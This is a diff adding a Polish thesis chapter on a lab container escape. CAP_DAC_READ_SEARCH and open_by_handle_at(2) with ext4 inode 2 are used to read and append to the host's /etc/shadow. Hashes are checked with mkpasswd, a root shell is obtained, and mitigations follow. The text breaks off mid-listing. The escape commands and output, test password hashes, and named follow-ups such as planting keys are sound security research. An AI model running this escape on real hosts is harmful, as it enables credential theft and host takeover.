@@ -2,11 +2,257 @@
 
 \section{Konfiguracja i architektura środowiska}\label{sec:cs3-srodowisko}
 
+Trzecie studium przypadku weryfikuje odporność mechanizmów izolacji kontenerowej na nadanie nadmiarowych przywilejów jądra w kontekście ochrony pliku \code{/etc/shadow} systemu gospodarza. Środowisko badawcze zbudowano na wydzielonej maszynie wirtualnej (Oracle VirtualBox) o nazwie hosta \code{sec} z zainstalowanym systemem Ubuntu 26.04.1 LTS (\textit{Resolute Raccoon}) oraz jądrem Linux w wersji \code{7.0.0-44-generic}. Rolę środowiska uruchomieniowego kontenerów pełnił silnik Docker w wersji \code{29.1.3} (współpracujący z demonem \code{containerd} i sterownikiem warstw \code{overlayfs}), wykorzystujący hierarchię grup kontrolnych drugiej generacji (\code{cgroup2fs}).
+
+Z perspektywy analizowanego wektora kluczową cechą konfiguracji systemu gospodarza jest umieszczenie katalogu głównego \code{/} oraz katalogu roboczego silnika kontenerów \code{/var/lib/docker} w ramach tego samego wolumenu logicznego LVM (\code{/dev/mapper/ubuntu--vg-ubuntu--lv}) sformatowanego systemem plików \code{ext4}. W takim układzie numer i-węzła katalogu głównego gospodarza przyjmuje deterministyczną wartość \code{2}. Szczegółowe parametry systemu gospodarza oraz badanego kontenera zestawiono w Tabeli \ref{tab:cs3-srodowisko}.
+
+\begin{table}[H]
+  \centering
+  \caption{Parametry środowiska testowego w Studium przypadku 3}\label{tab:cs3-srodowisko}
+  \tablefont
+  \begin{tabularx}{\linewidth}{L{3.8cm} Y}
+    \toprule
+    \hcell{Komponent} & \hcell{Konfiguracja i obserwowane parametry} \\
+    \midrule
+    System gospodarza (\code{sec}) & Ubuntu 26.04.1 LTS (\textit{resolute}), jądro \code{7.0.0-44-generic} (\code{x86\_64}), VirtualBox \\
+    Grupy kontrolne i system plików & \code{cgroup2fs}; wspólny wolumen \code{ext4} (\code{/dev/mapper/ubuntu--vg-ubuntu--lv}, urządzenie \code{252:0}) dla \code{/} i \code{/var/lib/docker}, i-węzeł główny \code{2} \\
+    Silnik konteneryzacji & Docker Engine \code{29.1.3} (klient i serwer), aktywne domyślne profile AppArmor oraz \code{seccomp}, wyłączone mapowanie \code{userns-remap} \\
+    Kontener testowy & Obraz \code{ubuntu:26.04} (ID instancji \code{a2dfb12e01a9}), uruchomiony wyłącznie z flagą \code{--cap-add=DAC\_READ\_SEARCH}, bez wolumenów \code{-v} ani trybu \code{--privileged} \\
+    Konta w bazie \code{/etc/shadow} hosta & Prawa \code{0640 root:shadow}; konto \code{root} ze skrótem \code{yescrypt} (\texttt{\$y\$}) oraz konto \code{cs3user} ze skrótem \code{SHA-512-crypt} (\texttt{\$6\$}) \\
+    \bottomrule
+  \end{tabularx}
+\end{table}
+
+Na systemie gospodarza utrzymano dwa konta z aktywnymi hasłami testowymi: konto administracyjne \code{root} oraz nieuprzywilejowane konto użytkownika \code{cs3user}. W bazie \code{/etc/shadow} hosta współistnieją dwa formaty skrótów opisane w Rozdziale \ref{sec:ochrona-bazy-hasel}: konto \code{cs3user}, utworzone podczas instalacji systemu, przechowuje skrót w algorytmie \code{SHA-512-crypt} (\code{$6$}), natomiast aktualizacja hasła dla konta \code{root} w działającym systemie została przetworzona przez domyślną konfigurację modułu \code{pam_unix} z użyciem funkcji pamięciowo-trudnej \code{yescrypt} (\code{$y$j9T$}). Zapis telemetrii bazowej hosta przed uruchomieniem kontenera przedstawia Listing \ref{lst:cs3-host-baseline}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Weryfikacja parametrów bazowych systemu gospodarza \texttt{sec}}, label={lst:cs3-host-baseline}]
+cs3user@sec:~$ uname -a
+Linux sec 7.0.0-44-generic #44-Ubuntu SMP PREEMPT_DYNAMIC Fri Nov  6 02:38:04 UTC 2026 x86_64 GNU/Linux
+cs3user@sec:~$ stat -fc %T /sys/fs/cgroup
+cgroup2fs
+cs3user@sec:~$ df -T / /var/lib/docker
+Filesystem                        Type 1K-blocks    Used Available Use% Mounted on
+/dev/mapper/ubuntu--vg-ubuntu--lv ext4  22530512 7392780  13967916  35% /
+/dev/mapper/ubuntu--vg-ubuntu--lv ext4  22530512 7392780  13967916  35% /
+cs3user@sec:~$ ls -id /
+2 /
+cs3user@sec:~$ sudo docker version --format 'Client: {{.Client.Version}} | Server: {{.Server.Version}}'
+Client: 29.1.3 | Server: 29.1.3
+cs3user@sec:~$ sudo ls -l /etc/shadow
+-rw-r----- 1 root shadow 1039 Dec  1 17:37 /etc/shadow
+\end{lstlisting}
+\end{minipage}
+
 \section{Charakterystyka wektora i analiza podatności}\label{sec:cs3-teoria-podatnosc}
+
+Analizowany wektor ucieczki z kontenera klasyfikowany jest w katalogu słabości jako \code{CWE-250} (\textit{Execution with Unnecessary Privileges}) \cite{mitre-cwe-250}, a w taksonomii \textit{MITRE ATT\&CK} odpowiada technice \code{T1611} (\textit{Escape to Host}) \cite{mitre-attack-t1611}. Historycznie podatność ta została spopularyzowana w 2014 roku przez Sebastiana Krahmera w eksperymencie \textit{Shocker} \cite{krahmer-shocker}, który wykazał, że pojedyncze uprawnienie \code{CAP_DAC_READ_SEARCH} pozwala na odczyt dowolnych plików systemu gospodarza za pomocą wywołania systemowego \code{open_by_handle_at(2)}. Po publikacji tej analizy projekt Docker usunął \code{CAP_DAC_READ_SEARCH} z domyślnej listy przywilejów kontenera \cite{docker-security-docs}, jednak w praktyce produkcyjnej administratorzy wciąż nadają je ręcznie przez flagę \code{--cap-add=DAC_READ_SEARCH} kontenerom realizującym kopie zapasowe, indeksowanie plików lub agentom monitoringu.
+
+\lead{Tożsamość konta root w kontenerze a kontekst administracyjny hosta}
+Aby właściwie ocenić naturę przełamania izolacji, należy wyraźnie rozróżnić status konta \code{root} w przestrzeni użytkownika kontenera od konta \code{root} na systemie gospodarza:
+\begin{itemize}
+    \item \textbf{Separacja przestrzeni nazw \code{mnt} i baz poświadczeń:} w warstwie systemu plików \code{root} wewnątrz kontenera nie jest tożsamy z kontem \code{root} hosta. Podczas uruchamiania kontenera demon wywołuje \code{pivot_root(2)}, przełączając korzeń procesu (\code{current->fs->root}) na wyizolowaną warstwę \code{OverlayFS} obrazu \cite[mount\_namespaces(7)]{linux-man-pages}. W rezultacie kontener posiada własne, niezależne pliki \code{/etc/passwd} oraz \code{/etc/shadow} (w których konto \code{root} ma zwykle zablokowane hasło znacznikiem \code{*}, a konta lokalne hosta w ogóle nie istnieją). Ponadto domyślny zestaw uprawnień Dockera ogranicza pulę capabilities kontenerowego \code{root} do 14 pozycji, odbierając m.in. \code{CAP_SYS_ADMIN} i \code{CAP_SYS_MODULE}.
+    \item \textbf{Wspólna tożsamość numeryczna w \code{init\_user\_ns}:} w domyślnej konfiguracji Dockera (bez włączonego mapowania przestrzeni użytkowników \code{userns-remap}) kontener nie tworzy nowej przestrzeni \code{user}. Oznacza to, że jądro Linux przypisuje procesowi \code{root} w kontenerze dokładnie te same identyfikatory \code{EUID = 0} i \code{FSUID = 0} w początkowej przestrzeni nazw \code{init_user_ns}, co procesom administracyjnym gospodarza, a domyślny zestaw przywilejów kontenera zawiera aktywne \code{CAP_DAC_OVERRIDE}. W konsekwencji jedyną przeszkodą powstrzymującą proces kontenera przed odczytem lub modyfikacją pliku \code{/etc/shadow} hosta jest brak deskryptora lub ścieżki prowadzącej poza punkt \code{pivot_root(2)} w przestrzeni \code{mnt}.
+\end{itemize}
+
+\lead{Przeciek referencji superbloku ext4 i warunkowa polityka seccomp Dockera}
+Nawet przy całkowitym braku jawnych wolumenów zadeklarowanych flagą \code{-v}, silnik Docker automatycznie montuje do wnętrza każdego kontenera trzy pliki konfiguracyjne sieci (\code{/etc/hosts}, \code{/etc/hostname} i \code{/etc/resolv.conf}) z katalogu \code{/var/lib/docker/containers/<container_id>/} na hoście. Ponieważ w badanym systemie \code{/var/lib/docker} leży na tym samym wolumenie \code{ext4} co katalog główny \code{/}, otwarcie pliku \code{/etc/hosts} wewnątrz kontenera tworzy deskryptor powiązany bezpośrednio ze strukturą \code{super_block} głównej partycji gospodarza.
+
+Istotną rolę odgrywa także domyślna polityka \code{seccomp} Dockera. Choć standardowy profil blokuje większość niebezpiecznych wywołań systemowych, reguła zezwalająca na \code{open_by_handle_at(2)} i \code{name_to_handle_at(2)} jest w silniku Docker powiązana warunkowo z posiadaniem \code{CAP_DAC_READ_SEARCH} \cite{docker-security-docs}. Ręczne dodanie flagi \code{--cap-add=DAC_READ_SEARCH} automatycznie odblokowuje więc oba wywołania na poziomie filtra \code{seccomp}, otwierając drogę do podsystemu VFS jądra.
+
+\lead{Mechanizm wywołania open\_by\_handle\_at(2) i ominięcie przestrzeni mnt}
+Interfejs uchwytów plikowych został wprowadzony do jądra Linux na potrzeby serwerów NFS w przestrzeni użytkownika i udostępnia parę wywołań \code{name_to_handle_at(2)} oraz \code{open_by_handle_at(2)} \cite[open\_by\_handle\_at(2)]{linux-man-pages}. Standardowa funkcja \code{open("/etc/shadow", ...)} wywołuje w warstwie VFS procedurę \code{path_init()}, która rozpoczyna trawersowanie od korzenia \code{current->fs->root} przypisanego do przestrzeni \code{mnt} kontenera, uniemożliwiając wyjście poza katalog główny kontenera przez sekwencję \code{../}.
+
+Wywołanie \code{open_by_handle_at(int mount_fd, struct file_handle *handle, int flags)} w funkcji jądra \code{do_handle_open()} działa całkowicie inaczej:
+\begin{enumerate}
+    \item \textbf{Weryfikacja przywileju w \code{init\_user\_ns}:} jądro wywołuje funkcję \code{capable(CAP_DAC_READ_SEARCH)}, która sprawdza uprawnienie wobec początkowej przestrzeni nazw użytkownika (\code{init_user_ns}) \cite[capabilities(7)]{linux-man-pages}. Przy braku \code{userns-remap} oraz obecności flagi \code{--cap-add=DAC_READ_SEARCH} kontrola kończy się sukcesem.
+    \item \textbf{Ekstrakcja superbloku:} jądro pobiera strukturę \code{vfsmount} oraz \code{super_block} powiązaną z deskryptorem \code{mount_fd} (otwartym na bindowanym pliku \code{/etc/hosts}), uzyskując bezpośrednie odniesienie do systemu plików \code{ext4} gospodarza.
+    \item \textbf{Bezpośrednie rozwiązanie i-węzła przez sterownik:} z pominięciem drzewa katalogów i przestrzeni \code{mnt}, jądro przekazuje binarny uchwyt \code{struct file_handle} do operacji eksportowych sterownika \code{ext4_fh_to_dentry()}. W systemie plików \code{ext4} katalog główny partycji ma stały numer i-węzła \code{EXT4_ROOT_INO = 2} oraz generację \code{0} (typ uchwytu \code{FILEID_INO32_GEN = 1}, rozmiar 8 bajtów).
+    \item \textbf{Przejęcie deskryptora korzenia hosta:} funkcja zwraca otwarty deskryptor katalogu \code{host_root_fd} wskazujący wprost na wpis \code{dentry} katalogu \code{/} systemu gospodarza. Od tego momentu względne wywołania \code{openat(host_root_fd, "etc/shadow", flags)} podlegają wyłącznie kontroli DAC dla \code{FSUID = 0} i \code{CAP_DAC_OVERRIDE}, zapewniając zarówno odczyt, jak i zapis w bazie haseł hosta.
+\end{enumerate}
+
+Należy zaznaczyć warunek brzegowy wektora: ucieczka prowadzi do katalogu \code{/etc} gospodarza wtedy, gdy punkt montowania przenoszony przez \code{/etc/hosts} współdzieli superblok z główną partycją systemu oraz używa przewidywalnych uchwytów (jak \code{ext4}). Wydzielenie \code{/var/lib/docker} na osobną partycję ogranicza zasięg \code{inode = 2} wyłącznie do korzenia wolumenu Dockera. Przepływ standardowy oraz mechanizm obejścia przestrzeni \code{mnt} zilustrowano na Rysunku \ref{fig:cs3-vfs-bypass}.
+
+\TikzFigure[0.95]{cs3/fhandle_vfs_bypass.tex}{Porównanie izolowanej ścieżki rozwiązywania nazw w przestrzeni \texttt{mnt} kontenera z obejściem granicy VFS przez \texttt{open\_by\_handle\_at(2)}.}{fig:cs3-vfs-bypass}
 
 \section{Przebieg eksploatacji i eskalacja uprawnień}\label{sec:cs3-eksploatacja}
 
+\lead{Rekonesans uprawnień i punktów montowania wewnątrz kontenera}
+Badawczy kontener \code{cs3_vuln} (ID \code{a2dfb12e01a9}) uruchomiono poleceniem \code{docker run -it --name cs3_vuln --cap-add=DAC_READ_SEARCH ubuntu:26.04 /bin/bash}. Wewnątrz powłoki kontenera zainstalowano pakiet kompilatora \code{gcc}, nagłówki \code{libc6-dev} oraz narzędzie \code{libcap2-bin} w celu inspekcji masek przywilejów oraz kompilacji lokalnego programu audytującego.
+
+Analiza wyjścia \code{grep Cap /proc/self/status} oraz \code{capsh --print} (Listing \ref{lst:cs3-container-recon}) potwierdziła obecność maski szesnastkowej \code{00000000a80425ff} w polach \code{CapPrm}, \code{CapEff} oraz \code{CapBnd}. W porównaniu do standardowej maski Dockera (\code{00000000a80425fb}) zapalony został wyłącznie bit nr 2 (\code{cap_dac_read_search}), przy zachowaniu domyślnego uprawnienia \code{cap_dac_override}. Jednocześnie inspekcja \code{/proc/self/mountinfo} ujawniła wyraźną różnicę między korzeniem kontenera (wpis \code{403}: system plików \code{overlay} zarządzany przez \code{containerd}) a plikiem \code{/etc/hosts} (wpis \code{414}: urządzenie blokowe \code{252:0}, system plików \code{ext4} na \code{/dev/mapper/ubuntu--vg-ubuntu--lv}). W izolowanym pliku \code{/etc/shadow} kontenera widniał wyłącznie zablokowany rekord \code{root:*:20763:0:99999:7:::}, bez konta \code{cs3user}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Rekonesans przywilejów, tablicy montowań i pliku \texttt{/etc/shadow} w kontenerze \texttt{a2dfb12e01a9}}, label={lst:cs3-container-recon}]
+root@a2dfb12e01a9:/# id
+uid=0(root) gid=0(root) groups=0(root)
+root@a2dfb12e01a9:/# grep Cap /proc/self/status
+CapInh: 0000000000000000
+CapPrm: 00000000a80425ff
+CapEff: 00000000a80425ff
+CapBnd: 00000000a80425ff
+CapAmb: 0000000000000000
+root@a2dfb12e01a9:/# capsh --print | head -n 2
+Current: cap_chown,cap_dac_override,cap_dac_read_search,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_net_bind_service,cap_net_raw,cap_sys_chroot,cap_mknod,cap_audit_write,cap_setfcap=ep
+Bounding set =cap_chown,cap_dac_override,cap_dac_read_search,cap_fowner,cap_fsetid,cap_kill,cap_setgid,cap_setuid,cap_setpcap,cap_net_bind_service,cap_net_raw,cap_sys_chroot,cap_mknod,cap_audit_write,cap_setfcap
+root@a2dfb12e01a9:/# grep -E ' / | /etc/hosts ' /proc/self/mountinfo
+403 321 0:51 / / rw,relatime - overlay overlay rw,lowerdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/3/fs:/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/2/fs:/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/1/fs,upperdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/4/fs,workdir=/var/lib/containerd/io.containerd.snapshotter.v1.overlayfs/snapshots/4/work,nouserxattr
+414 403 252:0 /var/lib/docker/containers/a2dfb12e01a91fddc8cee8adb66e08fdd74e15656dcbd02c79d12254c07fe7fe/hosts /etc/hosts rw,relatime - ext4 /dev/mapper/ubuntu--vg-ubuntu--lv rw
+root@a2dfb12e01a9:/# grep -E '^root:|^cs3user:' /etc/shadow
+root:*:20763:0:99999:7:::
+\end{lstlisting}
+\end{minipage}
+
+\lead{Implementacja i wykonanie programu audytującego}
+W kolejnym kroku wewnątrz kontenera utworzono program w języku C (\code{/tmp/vfs_handle_audit.c}), którego kompletny kod źródłowy zamieszczono w Załączniku \ref{app:cs3-kod} (Listing \ref{lst:cs3-audit-code}). Aplikacja konstruuje 8-bajtową strukturę uchwytu \code{ext4_ino32_handle} o typie \code{FILEID_INO32_GEN} (\code{1}) z numerem i-węzła \code{2} oraz generacją \code{0}, otwiera plik \code{/etc/hosts} jako \code{mount_fd}, a następnie wywołuje \code{open_by_handle_at(2)}. Po uzyskaniu deskryptora katalogu głównego hosta (\code{host_root_fd}) program wykonuje dwuetapową weryfikację wpływu na bazę haseł: najpierw otwiera \code{etc/shadow} w trybie \code{O_RDONLY} w celu odczytu skrótów \code{root} i \code{cs3user}, a następnie w trybie \code{O_WRONLY | O_APPEND}, dopisując znacznik diagnostyczny \code{# write access is successful}.
+
+Kompilacja z flagami \code{-Wall -Wextra -O2} przebiegła bez ostrzeżeń, generując plik binarny o rozmiarze 16584 bajtów. Uruchomienie \code{./vfs_handle_audit} (Listing \ref{lst:cs3-exploit-run}) spowodowało zwrócenie deskryptora \code{host_root_fd = 4} dla i-węzła nr 2 systemu plików \code{ext4} gospodarza, odczyt pełnych rekordów \code{root} i \code{cs3user} z pliku \code{/etc/shadow} hosta oraz dopisanie nowego wiersza w chronionym pliku.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Kompilacja i wykonanie programu \texttt{vfs\_handle\_audit} wewnątrz kontenera \texttt{cs3\_vuln}}, label={lst:cs3-exploit-run}]
+root@a2dfb12e01a9:/tmp# gcc -Wall -Wextra -O2 -o /tmp/vfs_handle_audit /tmp/vfs_handle_audit.c
+root@a2dfb12e01a9:/tmp# ls -l /tmp/vfs_handle_audit /tmp/vfs_handle_audit.c
+-rwxr-xr-x 1 root root 16584 Dec  1 18:47 /tmp/vfs_handle_audit
+-rw-r--r-- 1 root root  3492 Dec  1 18:46 /tmp/vfs_handle_audit.c
+root@a2dfb12e01a9:/tmp# ./vfs_handle_audit
+[*] VFS Boundary Audit: testing open_by_handle_at(2) isolation...
+[+] Opened /etc/hosts as mount_fd = 3
+[!] BOUNDARY BYPASSED: Obtained host_root_fd = 4 (inode 2)
+[!] CONFIDENTIALITY BREACH: Read access to host /etc/shadow succeeded!
+    Host /etc/shadow -> root:$y$j9T$/UBPp3GYY.pW.cok3Rvw0.$yEALo9gSEMkVKfstyihbdYkS3PijrfF97MVKddASJM3:20787:0:99999:7:::
+    Host /etc/shadow -> cs3user:$6$Jm/0n0X8QASRSKTi$yXtGEzAce6UgbpZhzbr56nLkaAhEXNv7K5.DXysuvoqdXYJ4tFDy3Y/j6F.FQL3l9uRPm6ue8DpZamlVhcq7K0:20787:0:99999:7:::
+[!] INTEGRITY BREACH: Appended '# write access is successful' to host /etc/shadow!
+\end{lstlisting}
+\end{minipage}
+
 \section{Analiza poeksploatacyjna}\label{sec:cs3-analiza-poeksploatacyjna}
+
+\lead{Naruszenie integralności pliku /etc/shadow i asymetria odczytu względem zapisu}
+Bezpośrednio po opuszczeniu kontenera sprawdzono stan rzeczywistego pliku \code{/etc/shadow} na maszynie gospodarza \code{sec}. Skrócone zestawienie zawartości przed i po wykonaniu programu \code{vfs_handle_audit} przedstawia Listing \ref{lst:cs3-shadow-diff}. Na końcu pliku (linia 35 rzeczywistego zrzutu po ataku) pojawił się wiersz \code{# write access is successful}, co jednoznacznie potwierdza naruszenie zarówno poufności, jak i integralności systemowej bazy haseł z poziomu nieuprzywilejowanego w zamyśle środowiska kontenerowego.
+
+Warto odnotować szczegół implementacyjny parserów systemowych: format \code{shadow(5)} nie traktuje znaku \code{#} jako komentarza, przez co narzędzia walidujące spójność bazy (np. \code{pwck -r}) zaklasyfikują dopisany wiersz jako błędny rekord. Uwierzytelnianie konta \code{root} przebiegło jednak bez zakłóceń, ponieważ funkcja biblioteczna \code{getspnam(3)} przeszukuje \code{/etc/shadow} sekwencyjnie od początku pliku i przerywa skanowanie po odnalezieniu pierwszego pasującego wpisu. Z punktu widzenia analizy ryzyka uzyskanie prawa zapisu (\code{O_WRONLY} / \code{O_RDWR}) poprzez \code{CAP_DAC_OVERRIDE} stanowi krytyczną eskalację: napastnik nie musi ponosić kosztu obliczeniowego łamania silnych skrótów \code{yescrypt} w trybie offline, lecz może bezpośrednio podmienić skrót hasła \code{root} w \code{/etc/shadow}, dopisać konto o \code{UID 0} w \code{/etc/passwd} albo umieścić klucz publiczny w \code{/root/.ssh/authorized_keys}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Zestawienie wybranych rekordów \texttt{/etc/shadow} na hoście \texttt{sec} przed i po eksploatacji}, label={lst:cs3-shadow-diff}]
+# Stan przed uruchomieniem programu audytującego (34 rekordy):
+root:$y$j9T$/UBPp3GYY.pW.cok3Rvw0.$yEALo9gSEMkVKfstyihbdYkS3PijrfF97MVKddASJM3:20787:0:99999:7:::
+[...]
+cs3user:$6$Jm/0n0X8QASRSKTi$yXtGEzAce6UgbpZhzbr56nLkaAhEXNv7K5.DXysuvoqdXYJ4tFDy3Y/j6F.FQL3l9uRPm6ue8DpZamlVhcq7K0:20787:0:99999:7:::
+sshd:!*:20787::::::
+dnsmasq:!:20788::::::
+
+# Stan po wykonaniu /tmp/vfs_handle_audit wewnątrz kontenera (35 linii):
+root:$y$j9T$/UBPp3GYY.pW.cok3Rvw0.$yEALo9gSEMkVKfstyihbdYkS3PijrfF97MVKddASJM3:20787:0:99999:7:::
+[...]
+cs3user:$6$Jm/0n0X8QASRSKTi$yXtGEzAce6UgbpZhzbr56nLkaAhEXNv7K5.DXysuvoqdXYJ4tFDy3Y/j6F.FQL3l9uRPm6ue8DpZamlVhcq7K0:20787:0:99999:7:::
+sshd:!*:20787::::::
+dnsmasq:!:20788::::::
+# write access is successful
+\end{lstlisting}
+\end{minipage}
+
+\lead{Weryfikacja kryptograficzna wykradzionych skrótów i scenariusz przejęcia sesji}
+Wyekstrahowane z kontenera rekordy ujawniły dwa różne algorytmy funkcji skrótu hasła (KDF):
+\begin{itemize}
+    \item \textbf{Konto \code{root} (\code{yescrypt}, identyfikator \code{$y$}):} ciąg \hash{$y$j9T$/UBPp3GYY.pW.cok3Rvw0.$yEALo9gSEMkVKfstyihbdYkS3PijrfF97MVKddASJM3} wykorzystuje parametr kosztowy \code{j9T} oraz 22-znakową losową sól \code{/UBPp3GYY.pW.cok3Rvw0.} \cite{libxcrypt-crypt}. Wysokie zapotrzebowanie na pamięć operacyjną czyni ten algorytm znacznie bardziej odpornym na równoległe łamanie z użyciem akceleratorów GPU.
+    \item \textbf{Konto \code{cs3user} (\code{SHA-512-crypt}, identyfikator \code{$6$}):} ciąg \hash{$6$Jm/0n0X8QASRSKTi$yXtGEzAce6UgbpZhzbr56nLkaAhEXNv7K5.DXysuvoqdXYJ4tFDy3Y/j6F.FQL3l9uRPm6ue8DpZamlVhcq7K0} opiera się na domyślnych 5000 rundach funkcji SHA-512 z solą \code{Jm/0n0X8QASRSKTi}. Ze względu na brak trudności pamięciowej koszt odzyskania hasła w ataku słownikowym offline (np. w narzędziach \textit{John the Ripper} lub \textit{Hashcat}) jest wielokrotnie niższy niż dla \code{yescrypt}.
+\end{itemize}
+
+Obecność unikalnych soli w obu rekordach uniemożliwia użycie klasycznych tablic tęczowych (\textit{rainbow tables}), ponieważ wynikowy kryptogram zależy od pary (hasło, sól), wymuszając osobne przeliczenie funkcji skrótu dla każdego celu. W celu sformalizowania dowodu poeksploatacyjnego w warunkach laboratoryjnych wykorzystano narzędzie \code{mkpasswd} do deterministycznego przeliczenia funkcji KDF dla znanych haseł testowych (\code{cs3root} i \code{cs3breakout}) przy użyciu soli wykradzionych z wnętrza kontenera, a następnie potwierdzono pełne przejęcie sesji administracyjnej gospodarza poleceniem \code{su - root} (Listing \ref{lst:cs3-hash-verify}). Warto podkreślić znaczenie kompromitacji skrótu \code{cs3user}: przy domyślnej konfiguracji demona OpenSSH w Ubuntu Server (\code{PermitRootLogin prohibit-password}) bezpośrednie zdalne logowanie hasłem na konto \code{root} jest zablokowane, więc słabszy skrót \code{$6$} stanowi w praktyce wektor wejścia na konto lokalne i punkt wyjścia do lokalnej eskalacji na \code{root}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, caption={Deterministyczna weryfikacja skrótów narzędziem \texttt{mkpasswd} oraz przejęcie powłoki \texttt{root@sec}}, label={lst:cs3-hash-verify}]
+cs3user@sec:~$ mkpasswd -m yescrypt -S '$y$j9T$/UBPp3GYY.pW.cok3Rvw0.' cs3root
+$y$j9T$/UBPp3GYY.pW.cok3Rvw0.$yEALo9gSEMkVKfstyihbdYkS3PijrfF97MVKddASJM3
+cs3user@sec:~$ mkpasswd -m sha-512  -S '$6$Jm/0n0X8QASRSKTi' cs3breakout
+$6$Jm/0n0X8QASRSKTi$yXtGEzAce6UgbpZhzbr56nLkaAhEXNv7K5.DXysuvoqdXYJ4tFDy3Y/j6F.FQL3l9uRPm6ue8DpZamlVhcq7K0
+cs3user@sec:~$ su - root
+Password:
+root@sec:~# whoami
+root
+root@sec:~# id
+uid=0(root) gid=0(root) groups=0(root)
+\end{lstlisting}
+\end{minipage}
 
 \section{Mitygacja podatności i weryfikacja zabezpieczeń}\label{sec:cs3-mitygacja}
 
+Po przywróceniu czystego pliku \code{/etc/shadow} gospodarza z kopii zapasowej (\code{/etc/shadow.bak}), podatny kontener \code{cs3_vuln} utrwalono poleceniem \code{docker commit} w postaci obrazu \code{cs3-audit:latest} (skrót \hash{sha256:51d06e63220912fbb55f3c337458617fe239437da7beec67aca84aad4b04220a}). Pozwoliło to powtórzyć identyczny test z wykorzystaniem niezmodyfikowanej binarki \code{/tmp/vfs_handle_audit} w trzech niezależnych warstwach obrony w głąb (\textit{defense-in-depth}) \cite{docker-security-docs}. Przebieg blokowania wywołania \code{open_by_handle_at(2)} na kolejnych bramach bezpieczeństwa jądra przedstawia Rysunek \ref{fig:cs3-defense-layers}.
+
+\TikzFigure[0.95]{cs3/fhandle_defense_layers.tex}{Mechanizm blokowania wektora ucieczki \texttt{open\_by\_handle\_at(2)} w trzech warstwach obronnych jądra Linux.}{fig:cs3-defense-layers}
+
+\lead{Warstwa 1: Zasada najmniejszych uprawnień (\code{--cap-drop=ALL} oraz nieuprzywilejowany \code{UID})}
+Pierwsza linia obrony polega na odebraniu kontenerowi wszystkich przywilejów jądra flagą \code{--cap-drop=ALL} oraz wymuszeniu wykonania procesu jako nieuprzywilejowany użytkownik (\code{--user 1000:1000}). W tym wariancie proces nie posiada ani \code{CAP_DAC_READ_SEARCH}, ani \code{CAP_DAC_OVERRIDE}, a wywołanie \code{open_by_handle_at(2)} zostaje natychmiast odrzucone błędem \code{EPERM} (\code{Operation not permitted, errno=1}).
+
+\lead{Warstwa 2: Bezwarunkowe filtrowanie wywołań systemowych (seccomp-bpf)}
+W środowiskach, w których kontener musi działać jako \code{UID 0} lub zachować podwyższone przywileje (np. celowo przetestowano sytuację z nadal włączoną flagą \code{--cap-add=DAC_READ_SEARCH}), skuteczną barierę stanowi jawna polityka \code{seccomp-bpf} blokująca wywołania \code{open_by_handle_at} oraz \code{name_to_handle_at} akcją \code{SCMP_ACT_ERRNO} (\code{errnoRet: 1}). Profil testowy \code{seccomp-deny-fhandle.json} użyty w eksperymencie prezentuje Listing \ref{lst:cs3-seccomp-profile}. Należy wyraźnie zaznaczyć, że użycie dyrektywy \code{defaultAction: SCMP_ACT_ALLOW} w powyższym pliku miało wyłącznie charakter diagnostyczny (izolacja pojedynczej zmiennej badawczej na tle bazowego testu); we wdrożeniach produkcyjnych należy stosować domyślny profil białej listy Dockera (\code{defaultAction: SCMP_ACT_ERRNO}) po usunięciu warunkowego wyjątku powiązanego z \code{CAP_DAC_READ_SEARCH}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=code, caption={Laboratoryjny profil \texttt{seccomp-deny-fhandle.json} blokujący obsługę uchwytów plikowych}, label={lst:cs3-seccomp-profile}]
+{
+  "defaultAction": "SCMP_ACT_ALLOW",
+  "architectures": [
+    "SCMP_ARCH_X86_64",
+    "SCMP_ARCH_X86",
+    "SCMP_ARCH_AARCH64"
+  ],
+  "syscalls": [
+    {
+      "names": [
+        "open_by_handle_at",
+        "name_to_handle_at"
+      ],
+      "action": "SCMP_ACT_ERRNO",
+      "errnoRet": 1
+    }
+  ]
+}
+\end{lstlisting}
+\end{minipage}
+
+\lead{Warstwa 3: Izolacja przestrzeni nazw użytkownika (userns-remap)}
+Trzecia warstwa obronna włącza remapping przestrzeni użytkowników w konfiguracji demona Dockera (\code{"userns-remap": "default"} w pliku \code{/etc/docker/daemon.json}). Po zrestartowaniu usługi i przeniesieniu obrazu \code{cs3-audit:latest} do nowej przestrzeni przechowywania sprawdzono plik \code{/proc/self/uid_map}, który potwierdził odwzorowanie kontenerowego \code{UID 0} na nieuprzywilejowany zakres identyfikatorów gospodarza (\code{100000}--\code{165535}). Mimo jawnego uruchomienia kontenera z flagą \code{--cap-add=DAC_READ_SEARCH} oraz braku własnego filtra \code{seccomp}, wywołanie \code{open_by_handle_at(2)} zostało odrzucone przez jądro kodem \code{EPERM}, ponieważ funkcja \code{capable()} weryfikuje przywilej w przestrzeni \code{init_user_ns}, w której odwzorowany proces nie posiada żadnych zdolności administracyjnych. Zapis przebiegu weryfikacji dla wszystkich trzech warstw obronnych przedstawia Listing \ref{lst:cs3-mitigation-tests}.
+
+\noindent\begin{minipage}{\linewidth}
+\begin{lstlisting}[style=terminal, breakatwhitespace=true, caption={Weryfikacja trzech warstw mitygacji na obrazie \texttt{cs3-audit:latest}}, label={lst:cs3-mitigation-tests}]
+# Warstwa 1: Odebranie wszystkich capabilities i nieuprzywilejowany UID 1000
+cs3user@sec:~$ sudo docker run --rm --cap-drop=ALL --user 1000:1000 cs3-audit:latest /tmp/vfs_handle_audit
+[*] VFS Boundary Audit: testing open_by_handle_at(2) isolation...
+[+] Opened /etc/hosts as mount_fd = 3
+[BLOCKED] open_by_handle_at(2) rejected by kernel: Operation not permitted (errno=1)
+
+# Warstwa 2: Profil seccomp-deny-fhandle.json przy aktywnym --cap-add=DAC_READ_SEARCH
